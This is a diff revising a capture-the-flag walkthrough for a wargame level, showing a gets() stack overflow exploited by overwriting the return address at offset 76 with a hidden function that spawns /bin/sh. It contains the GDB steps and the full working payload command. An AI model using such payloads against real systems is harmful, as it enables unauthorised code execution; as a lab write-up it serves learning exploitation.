@@ -1,16 +1,52 @@
-# Walkthrough for level1
+========================================
+level1 walkthrough 
+========================================
+Goal: overflow via gets to overwrite the return address (EIP) with the unused run() function,
+      which calls system("/bin/sh").
+Bug:  gets() does no length check -> stack buffer overflow.
+Offset: 76
 
-1. Ran `./level1` with no argument → program waited for input, then quit.
-2. Started GDB with `gdb level1`.
-3. Ran `disas main` → saw `main` only calls `gets()` into an 80-byte buffer, nothing else.
-4. Ran `info function` → found a function called `run`, not called from `main`.
-5. Ran `disas run` → saw it calls `system()` with an address as argument.
-6. Ran `x/s 0x8048584` on that address → confirmed the string is `"/bin/sh"`.
-7. Needed to overwrite EIP to jump to `run` instead of returning normally (buffer overflow via `gets`).
-8. Created a payload with `python -c 'print "B"*80' > /tmp/payload`.
-9. Ran `r < /tmp/payload` in GDB → got a segfault, EIP overwritten with `0x42424242`.
-10. Reduced the payload with `python -c 'print "B"*76' > /tmp/payload`.
-11. Ran `r < /tmp/payload` again → got a different crash (`SIGILL` in `libc`), confirming EIP offset is `76`.
-12. Built the final payload with `python -c 'print "B"*76+"\x44\x84\x04\x08"' > /tmp/payload` (76 `B` bytes + address of `run` in little-endian).
-13. Ran `cat /tmp/payload - | ./level1` to keep stdin open after the overflow.
-14. Got a shell, checked with `whoami` → confirmed `level2`.
+
+-- STEP 1: Check behavior --
+[shell]
+./level1
+Note: It just reads input and exits. Looks like gets() reads stdin.
+
+
+-- STEP 2: Read main and find the hidden function --
+[GDB]
+gdb level1
+disas main
+info function
+disas run
+x/s 0x8048584
+Note: main only does gets() into an 80-byte buffer (sub esp,0x50) -> overflowable.
+      info function shows run(0x08048444), never called. run calls system(arg);
+      arg 0x8048584 is the string "/bin/sh". -> jump here to get a shell.
+
+
+-- STEP 3: Find the offset (80 -> 76) --
+[shell]
+python -c 'print "B"*80' > /tmp/payload
+[GDB]
+r < /tmp/payload
+Note: EIP = 0x42424242 -> we overwrote past the return address. Try 76 next.
+
+[shell]
+python -c 'print "B"*76' > /tmp/payload
+[GDB]
+r < /tmp/payload
+Note: Crash changes to SIGILL. gets()'s trailing \0 corrupted the lowest byte of the
+      return address. Behavior changes between 80 and 76 -> return address starts at offset 76.
+
+
+-- STEP 4: Final payload --
+[shell]
+python -c 'print "B"*76+"\x44\x84\x04\x08"' > /tmp/payload
+cat /tmp/payload - | ./level1
+whoami
+Note: B*76 (padding) + run's address (0x08048444, little-endian). On ret, EIP becomes run.
+      cat ... - keeps stdin open for the shell. whoami -> level2.
+
+One-liner: "gets overflows the buffer. At offset 76 I overwrite the return address with run's
+            address, so ret jumps to run, which calls system(\"/bin/sh\")."
